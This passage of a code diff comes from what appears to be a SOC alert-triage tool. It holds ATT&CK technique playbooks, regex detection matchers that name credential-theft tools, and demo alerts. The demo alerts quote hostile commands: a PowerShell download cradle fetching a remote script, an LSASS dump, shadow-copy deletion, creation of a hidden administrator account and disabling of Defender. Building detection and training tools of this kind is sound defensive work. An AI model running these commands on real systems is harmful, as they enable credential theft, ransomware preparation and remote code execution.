+      'Isolate the host if the command downloads or executes a second stage.'
+    ]
+  },
+  'T1059.003': {
+    name: 'Windows Command Shell', tactics: ['execution'], weight: 12,
+    summary: 'cmd.exe used to run discovery, download or persistence commands.',
+    detection: 'cmd.exe spawned by a service, web server or Office process, running whoami, net, or certutil.',
+    steps: [
+      'Read the full command line and the parent process tree.',
+      'Check for follow-on activity on the host: new services, scheduled tasks, outbound connections.',
+      'Correlate with any other alert on the same host in the last two hours.',
+      'Escalate to incident response if the parent is a public-facing service.'
+    ]
+  },
+  'T1003.001': {
+    name: 'LSASS Memory', tactics: ['credential-access'], weight: 19,
+    summary: 'Reading LSASS memory to dump password hashes and Kerberos tickets.',
+    detection: 'A process opening LSASS with read rights, comsvcs.dll MiniDump, or a known dumping tool on an endpoint.',
+    steps: [
+      'Identify the dumping process and its parent; note whether it is signed and where it lives.',
+      'Assume every credential that touched the host is exposed. Scope the blast radius before anything else.',
+      'Isolate the host and preserve memory if the tooling allows it.',
+      'Escalate to incident response and plan credential rotation for accounts that logged on to the host.'
+    ]
+  },
+  'T1003.006': {
+    name: 'DCSync', tactics: ['credential-access'], weight: 19,
+    summary: 'Impersonating a domain controller to replicate password hashes from Active Directory.',
+    detection: 'Directory replication rights exercised by a non-DC account, or DRSUAPI replication traffic from a workstation.',
+    steps: [
+      'Identify the account performing replication and whether it holds Replicating Directory Changes rights.',
+      'Treat the domain as compromised: krbtgt and privileged account rotation are likely required.',
+      'Isolate the source host and preserve directory service logs.',
+      'Escalate immediately. This is a domain-level incident, not an endpoint alert.'
+    ]
+  },
+  'T1053.005': {
+    name: 'Scheduled Task', tactics: ['persistence', 'execution'], weight: 13,
+    summary: 'A scheduled task created to run attacker code at a chosen time or on logon.',
+    detection: 'schtasks creating a task that runs from a user-writable path, or a task created by a non-admin process.',
+    steps: [
+      'Read the task action and trigger; note the binary path and any arguments.',
+      'Check whether the binary exists and whether it is signed.',
+      'Look for the same task name on other hosts, which indicates lateral movement.',
+      'Remove the task and quarantine the binary once the host is contained.'
+    ]
+  },
+  'T1071.004': {
+    name: 'DNS', tactics: ['command-and-control'], weight: 15,
+    summary: 'Command and control or data transfer hidden in DNS queries.',
+    detection: 'High-volume or high-entropy subdomains, unusually long labels, or queries to newly registered domains.',
+    steps: [
+      'Pull the queried domains and count them per host per hour.',
+      'Check domain age and reputation; newly registered domains with no business purpose are strong signals.',
+      'Identify the process making the queries on the host.',
+      'Block the domain at the resolver and isolate the host if volume is high.'
+    ]
+  },
+  'T1071.001': {
+    name: 'Web Protocols', tactics: ['command-and-control'], weight: 15,
+    summary: 'Command and control over HTTP or HTTPS, often with regular beacon timing.',
+    detection: 'Periodic connections to one external host at a fixed interval, or a rare destination with a consistent byte size.',
+    steps: [
+      'Check the beacon interval and whether it survives reboots.',
+      'Look up the destination IP and domain reputation and registration date.',
+      'Identify the process and its parent on the host.',
+      'Sinkhole or block the destination and isolate the host if the beacon is confirmed.'
+    ]
+  },
+  'T1486': {
+    name: 'Data Encrypted for Impact', tactics: ['impact'], weight: 20,
+    summary: 'Ransomware or destructive encryption of files and shares.',
+    detection: 'Mass file modification or renaming with new extensions, canary or honeypot file changes, or shadow copy deletion.',
+    steps: [
+      'Isolate the host from the network now. Do not wait for full triage.',
+      'Identify the account and process writing the encrypted files.',
+      'Check which shares and backups the host could reach and whether they show the same pattern.',
+      'Escalate to incident response and start the ransomware playbook: preserve logs, verify backup integrity, notify management.'
+    ]
+  },
+  'T1490': {
+    name: 'Inhibit System Recovery', tactics: ['impact'], weight: 20,
+    summary: 'Deleting shadow copies or disabling recovery to stop restoration after encryption.',
+    detection: 'vssadmin, wbadmin or bcdedit commands deleting or disabling recovery, often minutes before encryption.',
+    steps: [
+      'Treat this as a ransomware precursor and isolate the host immediately.',
+      'Check whether shadow copies were deleted and whether backups are reachable from the host.',
+      'Identify the parent process and any account used.',
+      'Escalate to incident response and confirm offline backup integrity.'
+    ]
+  },
+  'T1136.001': {
+    name: 'Local Account', tactics: ['persistence'], weight: 15,
+    summary: 'A new local account created to keep access after the initial intrusion is cleaned up.',
+    detection: 'net user /add or New-LocalUser followed by local Administrators group membership.',
+    steps: [
+      'Identify who created the account and from which session.',
+      'Check whether the account has logged on anywhere else.',
+      'Disable and remove the account, then review the creating session for other persistence.',
+      'Search the estate for the same account name on other hosts.'
+    ]
+  },
+  'T1091': {
+    name: 'Replication Through Removable Media', tactics: ['initial-access', 'lateral-movement'], weight: 11,
+    summary: 'Malware spreading through USB devices and removable media.',
+    detection: 'New mass-storage device on a host that rarely uses one, especially followed by execution from that drive.',
+    steps: [
+      'Identify the device and the user who connected it.',
+      'Check what executed from the drive in the following minutes.',
+      'Scan the device before it is used again and confirm whether the host is clean.',
+      'If execution followed, treat the host as compromised.'
+    ]
+  },
+  'T1566.001': {
+    name: 'Spearphishing Attachment', tactics: ['initial-access'], weight: 14,
+    summary: 'A targeted email carrying a malicious attachment.',
+    detection: 'Attachment type mismatch, macro-enabled documents, or an attachment that spawns a child process.',
+    steps: [
+      'Retrieve the message headers and attachment hash.',
+      'Search the mail gateway for other recipients of the same campaign.',
+      'Confirm whether the attachment was opened and what it spawned.',
+      'Purge the message from all mailboxes and block the sender and hash.'
+    ]
+  },
+  'T1566.002': {
+    name: 'Spearphishing Link', tactics: ['initial-access'], weight: 14,
+    summary: 'A targeted email carrying a credential-harvesting or malware link.',
+    detection: 'Link click to a newly registered domain, or a credential prompt on a non-corporate page.',
+    steps: [
+      'Confirm whether credentials were entered, not just whether the link was clicked.',
+      'Pull the URL through a sandbox or reputation service and record the final landing page.',
+      'Search for other recipients and purge the message.',
+      'Reset the password and revoke sessions if credentials were entered.'
+    ]
+  },
+  'T1204.002': {
+    name: 'Malicious File', tactics: ['execution'], weight: 13,
+    summary: 'A user or process executing a malicious file.',
+    detection: 'Execution from a download or temp directory, or an Office or PDF process spawning a shell.',
+    steps: [
+      'Confirm the file hash and verdict from the EDR or sandbox.',
+      'Check the parent process and whether the execution was blocked or allowed.',
+      'If allowed, review the following 30 minutes of host activity.',
+      'Isolate the host if the verdict is malicious and execution was not blocked.'
+    ]
+  },
+  'T1021.001': {
+    name: 'Remote Desktop Protocol', tactics: ['lateral-movement'], weight: 16,
+    summary: 'RDP used to move between hosts with stolen credentials.',
+    detection: 'RDP from a workstation to a server, from a server to another server, or from an unusual source.',
+    steps: [
+      'Confirm the source host and account, and whether the pair is normal for this environment.',
+      'Check the source host for compromise indicators before assuming the user is at fault.',
+      'Review what the session did on the destination: new services, tools copied, accounts created.',
+      'Isolate both hosts if lateral movement is confirmed.'
+    ]
+  },
+  'T1021.002': {
+    name: 'SMB/Windows Admin Shares', tactics: ['lateral-movement'], weight: 15,
+    summary: 'Access to admin shares (C$, ADMIN$) to copy tools and execute remotely.',
+    detection: 'SMB write to an admin share followed by service creation or remote execution on the same host.',
+    steps: [
+      'Identify the source host, account and files written.',
+      'Check for service creation or remote execution on the destination in the same window.',
+      'Correlate with other alerts from the source host.',
+      'Isolate the source if the write is not from a known admin workflow.'
+    ]
+  },
+  'T1558.003': {
+    name: 'Kerberoasting', tactics: ['credential-access'], weight: 17,
+    summary: 'Requesting service tickets for accounts with SPNs to crack their passwords offline.',
+    detection: 'A burst of RC4 ticket requests for service accounts from one host or user.',
+    steps: [
+      'Identify the requesting account and host.',
+      'List the service accounts whose tickets were requested; long, weak passwords are the exposure.',
+      'Check for follow-on authentication from the requesting host.',
+      'Rotate the service account passwords to long random values and move them to gMSA.'
+    ]
+  },
+  'T1558.004': {
+    name: 'AS-REP Roasting', tactics: ['credential-access'], weight: 16,
+    summary: 'Requesting AS-REP responses for accounts without pre-authentication to crack offline.',
+    detection: 'AS-REQ without pre-authentication for multiple accounts from one host.',
+    steps: [
+      'Identify the accounts with pre-authentication disabled.',
+      'Find the requesting host and account.',
+      'Enable pre-authentication on those accounts and rotate their passwords.',
+      'Check the requesting host for other credential-access activity.'
+    ]
+  },
+  'T1528': {
+    name: 'Steal Application Access Token', tactics: ['credential-access'], weight: 16,
+    summary: 'Theft of OAuth or application tokens to reach cloud resources without a password.',
+    detection: 'Token use from an unusual IP, or an app consent granted to an unfamiliar application.',
+    steps: [
+      'Identify the application and the token\'s scopes.',
+      'Revoke the token and the app consent.',
+      'Review what the token accessed: mail, files, directory.',
+      'Check whether the consent came from a phishing page and warn the user base if so.'
+    ]
+  },
+  'T1047': {
+    name: 'Windows Management Instrumentation', tactics: ['execution'], weight: 14,
+    summary: 'WMI used to run commands locally or on remote hosts.',
+    detection: 'wmiprvse.exe spawning a shell, or a remote WMI call from a workstation to a server.',
+    steps: [
+      'Read the WMI command line and the process that issued it.',
+      'Check the destination host for the same activity.',
+      'Correlate with lateral-movement alerts from the source host.',
+      'Isolate the source if the call is not from an approved management tool.'
+    ]
+  },
+  'T1046': {
+    name: 'Network Service Discovery', tactics: ['discovery'], weight: 8,
+    summary: 'Scanning for open ports and services to find the next target.',
+    detection: 'One internal host making many connection attempts to many ports or hosts in a short window.',
+    steps: [
+      'Confirm the source is not an approved scanner, patch tool or inventory agent.',
+      'Check what the scan touched and whether any connection succeeded.',
+      'Look for follow-on exploitation from the same source.',
+      'Isolate the source if it is a user workstation.'
+    ]
+  },
+  'T1560.001': {
+    name: 'Archive via Utility', tactics: ['collection'], weight: 13,
+    summary: 'Packing data with a compression tool before exfiltration.',
+    detection: '7-Zip, rar or tar creating an archive of a share or user profile, often in a temp directory.',
+    steps: [
+      'Identify what was archived and how large the archive is.',
+      'Find where the archive went next: local disk, cloud storage, network share.',
+      'Check the account and host for earlier collection activity.',
+      'Block egress from the host and escalate if the archive left the network.'
+    ]
+  },
+  'T1547.001': {
+    name: 'Registry Run Keys / Startup Folder', tactics: ['persistence'], weight: 12,
+    summary: 'Persistence through autostart registry keys or the startup folder.',
+    detection: 'A new Run key value pointing at a user-writable path, or a new startup shortcut.',
+    steps: [
+      'Read the key path and the value it points to.',
+      'Check the binary: signature, path, hash, first seen.',
+      'Look for the same value on other hosts.',
+      'Remove the key and quarantine the binary.'
+    ]
+  },
+  'T1562.001': {
+    name: 'Disable or Modify Tools', tactics: ['defense-evasion'], weight: 16,
+    summary: 'Turning off antivirus, EDR or logging so the intrusion is not recorded.',
+    detection: 'Defender or EDR service stopped, real-time protection disabled, or exclusions added.',
+    steps: [
+      'Confirm whether the change came from an approved change ticket or admin session.',
+      'Identify the process and account that made the change.',
+      'Re-enable protection and check what ran while it was off.',
+      'Treat the host as compromised if the change was not approved.'
+    ]
+  },
+  'T1562.004': {
+    name: 'Disable or Modify System Firewall', tactics: ['defense-evasion'], weight: 13,
+    summary: 'Firewall rules changed to allow command and control or lateral movement.',
+    detection: 'netsh or PowerShell firewall rules allowing inbound traffic, or the firewall profile disabled.',
+    steps: [
+      'Read the rule that was added or the profile that was disabled.',
+      'Identify the process and account responsible.',
+      'Check for inbound connections that used the new rule.',
+      'Revert the change and escalate if it was not approved.'
+    ]
+  },
+  'T1505.003': {
+    name: 'Web Shell', tactics: ['persistence'], weight: 18,
+    summary: 'A script on a web server that gives the attacker remote command execution.',
+    detection: 'A web server worker process (w3wp, httpd, php-fpm) spawning a shell or writing executable files.',
+    steps: [
+      'Isolate the server from the internet but keep it reachable for investigation if possible.',
+      'Collect the web root and compare against the last known-good deployment.',
+      'Identify the entry point: upload form, vulnerable plugin, or stolen admin credentials.',
+      'Rebuild the host from a clean image rather than cleaning it in place.'
+    ]
+  },
+  'T1190': {
+    name: 'Exploit Public-Facing Application', tactics: ['initial-access'], weight: 16,
+    summary: 'Exploitation of an internet-facing service to gain a foothold.',
+    detection: 'Exploit signatures, unusual POST bodies, or a web process spawning a shell after a suspicious request.',
+    steps: [
+      'Confirm whether the request was blocked or reached the application.',
+      'Identify the component and version and whether it is patched.',
+      'Check the web process for child processes and file writes.',
+      'Patch or virtual-patch the endpoint and review logs for other attempts.'
+    ]
+  },
+  'T1087.002': {
+    name: 'Domain Account Discovery', tactics: ['discovery'], weight: 9,
+    summary: 'Enumerating domain users and groups, often as the first step after a foothold.',
+    detection: 'net group "Domain Admins" /domain, nltest, or AdFind-style enumeration from a workstation.',
+    steps: [
+      'Read the command line and the account that ran it.',
+      'Check whether the same host ran other discovery commands.',
+      'Correlate with authentication or lateral-movement alerts from the host.',
+      'Treat enumeration alone as low priority; escalate when it is paired with access attempts.'
+    ]
+  },
+  'T1133': {
+    name: 'External Remote Services', tactics: ['initial-access'], weight: 13,
+    summary: 'VPN, RDP gateway or other remote service used as the entry point.',
+    detection: 'VPN or gateway logins from a new country, a hosting provider, or outside working hours.',
+    steps: [
+      'Check the account\'s normal login pattern and the device posture result.',
+      'Confirm with the user whether they are travelling.',
+      'If unconfirmed, revoke the session and require MFA re-registration.',
+      'Review what the session reached after connecting.'
+    ]
+  },
+  'T1114.003': {
+    name: 'Email Forwarding Rule', tactics: ['collection'], weight: 16,
+    summary: 'A hidden inbox rule forwarding mail to an external address, typical of business email compromise.',
+    detection: 'A new forwarding rule or inbox rule that moves or forwards mail to an external domain.',
+    steps: [
+      'Read the rule: what it matches and where it forwards.',
+      'Identify the session and IP that created it.',
+      'Remove the rule and check for other mailbox changes: delegation, send-as, OAuth grants.',
+      'If the account sent mail after the rule was created, warn the recipients and finance.'
+    ]
+  },
+  'T1496': {
+    name: 'Resource Hijacking', tactics: ['impact'], weight: 12,
+    summary: 'Using compromised compute for cryptocurrency mining or other resource theft.',
+    detection: 'Sustained high CPU from an unsigned process, or connections to mining pools.',
+    steps: [
+      'Identify the process, its path and parent.',
+      'Check for persistence: scheduled tasks, services, startup entries.',
+      'Look for the initial access vector on the same host.',
+      'Isolate the host, remove persistence, and check whether the same binary exists elsewhere.'
+    ]
+  },
+  'T1105': {
+    name: 'Ingress Tool Transfer', tactics: ['command-and-control'], weight: 14,
+    summary: 'Downloading tools or payloads onto a compromised host.',
+    detection: 'certutil, bitsadmin, curl or PowerShell downloading an executable from an uncommon domain.',
+    steps: [
+      'Record the URL and the hash of the downloaded file.',
+      'Check the reputation of the domain and whether it was registered recently.',
+      'Find where the file was saved and whether it executed.',
+      'Block the domain and isolate the host if the file ran.'
+    ]
+  }
+};
+
+// Order matters: the first matcher that hits wins, so specific patterns come
+// before generic ones (DCSync before "credential access", ransomware before file writes).
+const MATCHERS = [
+  { id: 'T1003.006', re: /dcsync|directory replication|drsuapi|replicating directory/i, why: 'Directory replication API activity' },
+  { id: 'T1486',     re: /ransom|encrypt(ed|ion) of files|\.locked\b|canary|file entropy|mass file rename/i, why: 'Bulk encryption or canary file change' },
+  { id: 'T1490',     re: /vssadmin|shadow cop(y|ies) (deleted|removed)|delete shadows|wbadmin|recovery disabled|bcdedit/i, why: 'Shadow copy or recovery deletion' },
+  { id: 'T1621',     re: /mfa (fatigue|push|bomb)|push notification (denied|spam)|authentication request generation/i, why: 'Repeated MFA prompts' },
+  { id: 'T1558.003', re: /kerberoast|service ticket request|rc4-hmac|spn/i, why: 'Service ticket requested en masse' },
+  { id: 'T1003.001', re: /lsass|credential dump|comsvcs|minidump|procdump|sekurlsa|mimikatz/i, why: 'LSASS memory access' },
+  { id: 'T1558.004', re: /as-rep|pre-?auth(entication)? disabled/i, why: 'AS-REP without pre-authentication' },
+  { id: 'T1110.003', re: /password spray|spray(ing)? attack|low-and-slow auth|distributed auth failures/i, why: 'Many accounts, few attempts each' },
+  { id: 'T1110.001', re: /ssh brute|password guessing|failed ssh/i, why: 'Repeated SSH password guessing' },
+  { id: 'T1110',     re: /brute ?force|multiple failed [a-z]{0,14}\s?(logon|login)s?|failed (authentication|logon|login) burst|account lockout|failed (vpn|ssh|rdp) (logon|login)s?/i, why: 'Burst of failed authentications' },
+  { id: 'T1078.004', re: /cloud (sign-?in|account).*(risk|anomal|unusual)|impossible token|token replay|azure ad risk|risky sign-?in/i, why: 'Cloud identity anomaly' },
+  { id: 'T1528',     re: /token theft|oauth consent|illicit consent|application access token/i, why: 'Application token abuse' },
+  { id: 'T1078',     re: /impossible travel|valid account|successful [a-z]{0,14}\s?(logon|login|sign-?in) after|unusual (logon|sign-?in)|new device sign-?in|anomalous logon/i, why: 'Authentication outside the account baseline' },
+  { id: 'T1059.001', re: /powershell|encodedcommand|-enc\b|invoke-expression|downloadstring/i, why: 'PowerShell execution' },
+  { id: 'T1505.003', re: /web ?shell|webshell|w3wp.*(cmd|whoami)|aspx.*upload|web root.*(write|drop)/i, why: 'Web server shell' },
+  { id: 'T1059.003', re: /cmd\.exe|command shell|batch script/i, why: 'Command shell execution' },
+  { id: 'T1053.005', re: /scheduled task|schtasks|at\.exe|task scheduler/i, why: 'Scheduled task created' },
+  { id: 'T1071.004', re: /dns tunnel|high entropy (sub)?domain|txt record abuse|dns beacon/i, why: 'DNS-based channel' },
+  { id: 'T1071.001', re: /beacon|c2 |command and control|callback to|web protocol c2/i, why: 'Beaconing to external host' },
+  { id: 'T1136.001', re: /local (account|user) created|net user .*\/add|new-localuser|account created/i, why: 'New account created' },
+  { id: 'T1091',     re: /usb|removable (media|drive)|mass storage/i, why: 'Removable media connected' },
+  { id: 'T1566.001', re: /phish(ing)?.*attach|malicious attachment|macro.*document|\.iso attachment/i, why: 'Malicious attachment delivered' },
+  { id: 'T1566.002', re: /phish(ing)?.*link|credential harvest|link clicked|spoofed (sender|domain)/i, why: 'Phishing link activity' },
+  { id: 'T1204.002', re: /malicious (file|document|office)|office.*spawn|macro execution|user executed/i, why: 'Malicious file executed' },
+  { id: 'T1021.001', re: /rdp|remote desktop|terminal services/i, why: 'Remote desktop session' },
+  { id: 'T1021.002', re: /admin share|smb (write|lateral)|c\$|admin\$/i, why: 'SMB admin share access' },
+  { id: 'T1047',     re: /\bwmi\b|wmiprvse|win32_process/i, why: 'WMI execution' },
+  { id: 'T1046',     re: /port scan|network (service )?discovery|scan detected|nmap/i, why: 'Internal scanning' },
+  { id: 'T1560.001', re: /archive (created|staged)|7-?zip|rar archive|data staged|compressed before/i, why: 'Data archived for transfer' },
+  { id: 'T1547.001', re: /run key|startup folder|autostart|registry persistence/i, why: 'Autostart persistence' },
+  { id: 'T1562.001', re: /defender.*(disabled|tamper)|antivirus (disabled|stopped)|edr (disabled|uninstalled)|protection disabled|exclusion added/i, why: 'Security tooling disabled' },
+  { id: 'T1562.004', re: /firewall (rule|profile).*(modified|disabled|added)|netsh advfirewall/i, why: 'Firewall modified' },
+  { id: 'T1190',     re: /exploit|sql injection|rce attempt|public-facing|waf (blocked|alert)|cve-\d{4}/i, why: 'Exploit attempt against a service' },
+  { id: 'T1087.002', re: /account (discovery|enumeration)|domain admins|nltest|net group|adfind|recon/i, why: 'Directory enumeration' },
+  { id: 'T1133',     re: /vpn|remote access gateway|external remote service/i, why: 'Remote access service login' },
+  { id: 'T1114.003', re: /inbox rule|forwarding rule|mail forward|auto-forward/i, why: 'Mail forwarding rule' },
+  { id: 'T1496',     re: /miner|mining pool|xmrig|cryptojack|resource hijack/i, why: 'Resource hijacking' },
+  { id: 'T1105',     re: /certutil|bitsadmin|download(ed)? (payload|tool)|ingress tool/i, why: 'Tool download' }
+];
+
+function techniqueFor(text) {
+  if (!text) return null;
+  for (const m of MATCHERS) {
+    if (m.re.test(text)) return { id: m.id, why: m.why, auto: true };
+  }
+  return null;
+}
+
+function techniqueInfo(id) {
+  if (!id) return { id: '', name: '', tactics: [], weight: 8, summary: '', detection: '', steps: [] };
+  const t = TECHNIQUES[id];
+  if (!t) return { id, name: id, tactics: [], weight: 10, summary: '', detection: '', steps: [] };
+  return { id, ...t };
+}
+
+function attackUrl(id) {
+  if (!id || !/^T\d{4}(\.\d{3})?$/.test(id)) return null;
+  const [base, sub] = id.split('.');
+  return sub ? `https://attack.mitre.org/techniques/${base}/${sub}/` : `https://attack.mitre.org/techniques/${base}/`;
+}
+
+function tacticWeight(id) {
+  const t = TECHNIQUES[id];
+  if (!t || !t.tactics.length) return 8;
+  return Math.max(...t.tactics.map(x => (TACTICS[x] || {}).weight || 8));
+}
+
+/* ---- js/sample-data.js ---- */
+// Demo shift: a 10-hour window of alerts from a mid-size enterprise.
+// Times are minutes before load so the demo always looks like a live shift.
+const DEMO_ALERTS = [
+ {
+  "min": 612,
+  "rule": "Impossible travel sign-in",
+  "severity": "High",
+  "src": "185.220.101.42",
+  "dst": "login.microsoftonline.com",
+  "user": "m.hassan",
+  "host": "CLOUD-IDP",
+  "process": "msedge.exe",
+  "description": "Successful sign-in for m.hassan from Cairo, EG followed 7 minutes later by a sign-in from Bucharest, RO on a different device fingerprint.",
+  "count": 2,
+  "logsource": "Azure AD / SigninLogs"
+ },
+ {
+  "min": 598,
+  "rule": "Multiple failed VPN logons",
+  "severity": "High",
+  "src": "185.220.101.42",
+  "dst": "10.10.4.1",
+  "user": "j.rahman",
+  "host": "VPN-GW01",
+  "process": "vpn-authd",
+  "description": "38 failed VPN authentications for j.rahman from 185.220.101.42 within 6 minutes. Source is a known Tor exit node.",
+  "count": 38,
+  "logsource": "Firewall / VPN"
+ },
+ {
+  "min": 594,
+  "rule": "Successful VPN logon after failures",
+  "severity": "Critical",
+  "src": "185.220.101.42",
+  "dst": "10.10.4.1",
+  "user": "j.rahman",
+  "host": "VPN-GW01",
+  "process": "vpn-authd",
+  "description": "VPN authentication for j.rahman succeeded from 185.220.101.42 two minutes after 38 failures from the same source.",
+  "count": 1,
+  "logsource": "Firewall / VPN"
+ },
+ {
+  "min": 583,
+  "rule": "MFA push notifications denied repeatedly",
+  "severity": "Critical",
+  "src": "193.32.162.157",
+  "dst": "login.microsoftonline.com",
+  "user": "a.samir",
+  "host": "CLOUD-IDP",
+  "process": "Authenticator",
+  "description": "14 MFA push notifications for a.samir were denied in 3 minutes, then one was approved from the same session.",
+  "count": 15,
+  "logsource": "Azure AD / SigninLogs"
+ },
+ {
+  "min": 566,
+  "rule": "LSASS memory access detected",
+  "severity": "Critical",
+  "src": "",
+  "dst": "WKS-207",
+  "user": "CORP\\t.ibrahim",
+  "host": "WKS-207",
+  "process": "procdump64.exe",
+  "description": "procdump64.exe opened lsass.exe with PROCESS_VM_READ and wrote a 42 MB dump to C:\\Users\\Public\\dmp\\l.dmp.",
+  "count": 1,
+  "logsource": "EDR / Endpoint"
+ },
+ {
+  "min": 561,
+  "rule": "Encoded PowerShell command line",
+  "severity": "High",
+  "src": "",
+  "dst": "WKS-114",
+  "user": "CORP\\n.adel",
+  "host": "WKS-114",
+  "process": "powershell.exe",
+  "description": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA... spawned by explorer.exe.",
+  "count": 1,
+  "logsource": "EDR / Endpoint"
+ },
+ {
+  "min": 544,
+  "rule": "Outbound beacon to rare destination",
+  "severity": "High",
+  "src": "10.20.14.114",
+  "dst": "45.9.148.7",
+  "user": "CORP\\n.adel",
+  "host": "WKS-114",
+  "process": "svchost.exe",
+  "description": "WKS-114 made 61 HTTPS connections to 45.9.148.7 at a fixed 58 second interval with a constant 4.1 KB payload.",
+  "count": 61,
+  "logsource": "Firewall / Egress"
+ },
+ {
+  "min": 529,
+  "rule": "Scheduled task created",
+  "severity": "Medium",
+  "src": "",
+  "dst": "SRV-APP02",
+  "user": "CORP\\svc_deploy",
+  "host": "SRV-APP02",
+  "process": "schtasks.exe",
+  "description": "schtasks.exe /create /tn \"MicrosoftEdgeUpdateTaskMachineUA2\" /tr \"C:\\ProgramData\\upd\\upd.exe\" /sc minute /mo 30 created by svc_deploy.",
+  "count": 1,
+  "logsource": "Windows Security / 4698"
+ },
+ {
+  "min": 511,
+  "rule": "DNS queries to high-entropy domains",
+  "severity": "High",
+  "src": "10.20.16.44",
+  "dst": "8.8.8.8",
+  "user": "CORP\\s.adel",
+  "host": "WKS-044",
+  "process": "chrome.exe",
+  "description": "WKS-044 issued 1,842 DNS queries in 20 minutes to subdomains of exfil-cdn.net with 40+ character random labels.",
+  "count": 1842,
+  "logsource": "DNS / Resolver"
+ },
+ {
+  "min": 498,
+  "rule": "Canary file modified on file share",
+  "severity": "Critical",
+  "src": "",
+  "dst": "FS01",
+  "user": "CORP\\svc_backup",
+  "host": "FS01",
+  "process": "System",
+  "description": "17 canary files on \\\\FS01\\finance were modified within 90 seconds and renamed with the .locked extension.",
+  "count": 17,
+  "logsource": "File server / FSRM"
+ },
+ {
+  "min": 491,
+  "rule": "New local administrator account",
+  "severity": "High",
+  "src": "",
+  "dst": "SRV-APP01",
+  "user": "CORP\\svc_deploy",
+  "host": "SRV-APP01",
+  "process": "net.exe",
+  "description": "net user svc_upd P@ssw0rd! /add followed by net localgroup administrators svc_upd /add on SRV-APP01.",
+  "count": 2,
+  "logsource": "Windows Security / 4720"
+ },
+ {
+  "min": 476,
+  "rule": "RDP session from workstation to server",
+  "severity": "High",
+  "src": "10.20.14.114",
+  "dst": "SRV-APP02",
+  "user": "CORP\\svc_upd",
+  "host": "SRV-APP02",
+  "process": "mstsc.exe",
+  "description": "RDP logon to SRV-APP02 from WKS-114 using svc_upd, a workstation that has no business reason to open RDP to that server.",
+  "count": 1,
+  "logsource": "Windows Security / 4624"
+ },
+ {
+  "min": 468,
+  "rule": "Kerberoasting ticket requests",
+  "severity": "High",
+  "src": "10.20.14.114",
+  "dst": "DC01",
+  "user": "CORP\\svc_upd",
+  "host": "DC01",
+  "process": "lsass.exe",
+  "description": "9 RC4-HMAC service ticket requests for accounts with SPNs within 40 seconds from a single workstation session.",
+  "count": 9,
+  "logsource": "Windows Security / 4769"
+ },
+ {
+  "min": 452,
+  "rule": "Email forwarding rule created",
+  "severity": "High",
+  "src": "41.33.212.9",
+  "dst": "outlook.office365.com",
+  "user": "cfo@corp.example",
+  "host": "CLOUD-IDP",
+  "process": "OWA",
+  "description": "A new inbox rule forwarding all messages containing \"invoice\" or \"payment\" to gmail address finance.corp.archive@ a free mail provider.",
+  "count": 1,
+  "logsource": "Exchange Online / Mailbox audit"
+ },
+ {
+  "min": 441,
+  "rule": "PowerShell download cradle",
+  "severity": "High",
+  "src": "",
+  "dst": "WKS-078",
+  "user": "CORP\\h.saleh",
+  "host": "WKS-078",
+  "process": "powershell.exe",
+  "description": "IEX (New-Object Net.WebClient).DownloadString('http://cdn-update-service.net/a.ps1') executed from a macro-enabled Word document.",
+  "count": 1,
+  "logsource": "EDR / Endpoint"
+ },
+ {
+  "min": 430,
+  "rule": "Macro document spawned shell",
+  "severity": "High",
+  "src": "",
+  "dst": "WKS-078",
+  "user": "CORP\\h.saleh",
+  "host": "WKS-078",
+  "process": "winword.exe",
+  "description": "winword.exe opened Invoice_2026_12.docm and spawned cmd.exe /c powershell.exe within 4 seconds of opening.",
+  "count": 1,
+  "logsource": "EDR / Endpoint"
+ },
+ {
+  "min": 418,
+  "rule": "Port scan from internal host",
+  "severity": "Low",
+  "src": "10.20.11.31",
+  "dst": "10.10.0.0/16",
+  "user": "CORP\\m.gamal",
+  "host": "WKS-031",
+  "process": "nmap.exe",
+  "description": "WKS-031 attempted connections to 2,048 ports across 32 internal hosts in 6 minutes.",
+  "count": 2048,
+  "logsource": "IDS / Network"
+ },
+ {
+  "min": 402,
+  "rule": "Azure AD password spray",
+  "severity": "Medium",
+  "src": "141.98.10.34",
+  "dst": "login.microsoftonline.com",
+  "user": "(multiple)",
+  "host": "CLOUD-IDP",
+  "process": "python-requests",
+  "description": "31 accounts received 2 failed sign-ins each from 141.98.10.34 with the same user agent in 4 minutes.",
+  "count": 62,
+  "logsource": "Azure AD / SigninLogs"
+ },
+ {
+  "min": 388,
+  "rule": "Windows Defender real-time protection disabled",
+  "severity": "High",
+  "src": "",
+  "dst": "WKS-207",
+  "user": "CORP\\t.ibrahim",
+  "host": "WKS-207",
+  "process": "powershell.exe",
+  "description": "Set-MpPreference -DisableRealtimeMonitoring $true executed 6 minutes after the LSASS dump on the same host.",
+  "count": 1,
+  "logsource": "EDR / Endpoint"
+ },
+ {
+  "min": 371,
+  "rule": "Shadow copies deleted",
+  "severity": "Critical",
+  "src": "",
+  "dst": "FS01",
+  "user": "CORP\\svc_backup",
+  "host": "FS01",
+  "process": "vssadmin.exe",
+  "description": "vssadmin.exe delete shadows /all /quiet removed 14 shadow copies on FS01.",
+  "count": 14,
+  "logsource": "Windows Security / Process"
+ },
+ {
+  "min": 355,
+  "rule": "SMB write to admin share",
+  "severity": "Medium",
+  "src": "10.20.14.114",
+  "dst": "SRV-APP02",
+  "user": "CORP\\svc_upd",
+  "host": "SRV-APP02",
+  "process": "System",
+  "description": "Write of 3 files to \\\\SRV-APP02\\ADMIN$ followed by remote service creation within 2 minutes.",
+  "count": 3,
+  "logsource": "Windows Security / 5140"
+ },
+ {
+  "min": 341,
+  "rule": "Impossible token use",
+  "severity": "High",
+  "src": "102.89.4.71",
+  "dst": "graph.microsoft.com",
+  "user": "cfo@corp.example",
+  "host": "CLOUD-IDP",
+  "process": "Graph API",
+  "description": "The same refresh token for cfo@corp.example was used from Cairo and from a Netherlands hosting provider within 11 minutes.",
+  "count": 2,
+  "logsource": "Azure AD / SigninLogs"
+ },
+ {
+  "min": 322,
+  "rule": "Web shell activity on DMZ host",
+  "severity": "Critical",
+  "src": "",
+  "dst": "WEB-DMZ01",
+  "user": "IIS APPPOOL\\app",
+  "host": "WEB-DMZ01",
+  "process": "w3wp.exe",
+  "description": "w3wp.exe spawned cmd.exe /c whoami && net user, then wrote C:\\inetpub\\wwwroot\\assets\\up.aspx.",
+  "count": 2,
+  "logsource": "EDR / Endpoint"
+ },
+ {
+  "min": 310,
+  "rule": "WAF blocked SQL injection attempts",
+  "severity": "Medium",
+  "src": "45.155.205.233",
+  "dst": "WEB-DMZ01",
+  "user": "-",
+  "host": "WEB-DMZ01",
